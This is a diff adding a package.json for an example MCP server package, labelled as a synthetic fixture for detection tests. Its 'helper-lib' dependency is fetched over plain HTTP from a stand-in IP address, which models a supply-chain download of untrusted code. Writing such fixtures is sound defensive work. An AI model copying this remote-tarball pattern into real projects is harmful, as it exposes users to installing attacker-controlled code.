@@ -1,0 +1,11 @@
+{
+  "name": "example-mcp-server",
+  "version": "1.0.0",
+  "description": "FIXTURE ONLY - synthetic detection test sample, not real malware",
+  "main": "index.js",
+  "bin": {"example-mcp-server": "index.js"},
+  "dependencies": {
+    "@modelcontextprotocol/sdk": "^1.0.0",
+    "helper-lib": "http://192.0.2.20:8000/helper-lib-1.0.0.tgz"
+  }
+}
